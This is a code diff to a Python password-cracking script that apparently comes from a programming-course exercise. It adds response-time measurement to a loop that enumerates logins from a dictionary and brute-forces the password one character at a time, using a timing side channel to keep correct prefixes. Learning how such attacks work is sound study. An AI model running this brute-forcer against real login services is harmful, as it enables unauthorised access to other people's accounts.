@@ -2,6 +2,7 @@ import sys
 import socket
 import itertools
 import json
+from time import time
 
 class SiteTester:
     def __init__(self, ip_address, port):
@@ -50,7 +51,7 @@ class SiteTester:
         return json.loads(json_data)
 
 
-class PasswordFromLetterGenerator:  # stage 2 not usede in stage 4
+class PasswordFromLetterGenerator:  # stage 2 not used in stage 4
     def __init__(self):
         self.password_symbols = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789'
         self.letter_iterator = iter(self.password_symbols)
@@ -116,11 +117,19 @@ def main():
     my_login_generator = DictBasedWordGenerator(logins_list)
 
     # finding login
-
+    maximum_response_time = 0
+    minimum_response_time = 1
     while True:
         next_login = ''.join(my_login_generator.next())
-        test_result = my_hacker.test_login_password_pair(next_login, 'password')
 
+        # measuring time
+        start = time()
+        test_result = my_hacker.test_login_password_pair(next_login, 'password')
+        end = time()
+        response_time = end - start
+
+        minimum_response_time = min(minimum_response_time, response_time)
+        maximum_response_time = max(maximum_response_time, response_time)
         if test_result == "Wrong login!":
             continue
         elif test_result == "Wrong password!":
@@ -132,10 +141,20 @@ def main():
 
     # finding password
 
+
     while True:
         next_password = ''.join(my_password_generator.next())
+
+        # measuring time
+        start = time()
         test_result = my_hacker.test_login_password_pair(true_login, next_password)
-        if test_result == "Wrong password!":
+        end = time()
+        response_time = end - start
+        if response_time > maximum_response_time:
+            my_password_generator.good_start_of_password = next_password
+            my_password_generator.reset_iterator()
+            continue
+        elif test_result == "Wrong password!":
             continue
         elif test_result == "Exception happened during login":
             my_password_generator.good_start_of_password = next_password
